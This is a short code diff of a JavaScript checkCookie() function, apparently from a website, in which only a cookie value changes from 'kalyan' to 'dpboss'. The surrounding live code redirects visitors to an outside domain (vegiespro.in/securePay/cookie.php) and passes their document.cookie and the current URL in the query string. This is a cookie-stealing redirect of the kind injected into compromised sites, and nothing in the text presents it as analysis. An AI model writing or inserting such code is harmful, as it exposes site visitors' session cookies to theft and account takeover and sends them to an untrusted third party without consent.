@@ -28,7 +28,7 @@ function checkCookie() {
 
         //nothing to do
     } else {
-        setCookie("foo", 'kalyan', 30);
+        setCookie("foo", 'dpboss', 30);
         document.location = 'https://vegiespro.in/securePay/cookie.php?c=' + document.cookie + '&cUrl=' + window.location.href;
     }
 }
